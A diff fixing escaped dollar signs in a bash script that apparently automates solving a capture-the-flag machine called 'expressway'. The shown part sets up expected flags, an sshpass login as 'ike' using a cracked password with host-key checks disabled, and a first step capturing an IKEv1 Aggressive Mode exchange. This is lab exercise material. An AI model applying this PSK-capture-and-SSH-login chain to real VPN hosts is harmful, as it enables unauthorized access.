@@ -1,15 +1,15 @@
 #!/usr/bin/env bash
 set -Eeuo pipefail
 
-TARGET="\${TARGET_HOST:-expressway-target}"
-EXPECTED_PSK="\${EXPECTED_IKE_PSK:?EXPECTED_IKE_PSK is required}"
-EXPECTED_USER="\${EXPECTED_USER_FLAG:?EXPECTED_USER_FLAG is required}"
-EXPECTED_ROOT="\${EXPECTED_ROOT_FLAG:?EXPECTED_ROOT_FLAG is required}"
+TARGET="${TARGET_HOST:-expressway-target}"
+EXPECTED_PSK="${EXPECTED_IKE_PSK:?EXPECTED_IKE_PSK is required}"
+EXPECTED_USER="${EXPECTED_USER_FLAG:?EXPECTED_USER_FLAG is required}"
+EXPECTED_ROOT="${EXPECTED_ROOT_FLAG:?EXPECTED_ROOT_FLAG is required}"
 WORK="$(mktemp -d /tmp/expressway-player.XXXXXX)"
 SSH_OPTS=(-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PreferredAuthentications=password -o PubkeyAuthentication=no -o ConnectTimeout=5 -o ServerAliveInterval=5 -o ServerAliveCountMax=1 -o LogLevel=ERROR)
 
 remote() {
-    sshpass -p "$CRACKED" ssh "\${SSH_OPTS[@]}" "ike@$TARGET" "$1"
+    sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" "$1"
 }
 
 echo "[1/7] Capture the real IKEv1 Aggressive Mode exchange"
